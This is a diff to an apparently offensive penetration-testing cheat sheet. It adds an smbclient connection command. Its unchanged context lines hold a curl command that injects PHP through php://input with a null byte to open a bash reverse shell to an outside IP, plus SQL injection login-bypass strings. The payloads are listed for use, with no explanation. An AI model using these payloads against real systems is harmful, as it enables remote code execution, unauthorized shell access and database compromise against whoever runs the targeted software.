@@ -86,6 +86,10 @@
 
 `curl -s --data "<? echo shell_exec('bash -i >& /dev/tcp/10.1.1.1/443 0>&1');?>" "http://target/admin.php?path=php://input%00"`
 
+##### SMBCLIENT ( use when connecting to smb share )    
+
+`smbclient -U user //1.1.1.1/share`    
+
 ##### Web SQL Bypasses        
 `' or 1=1 LIMIT 1 --`    
 `' or 1=1 LIMIT 1 -- -`    
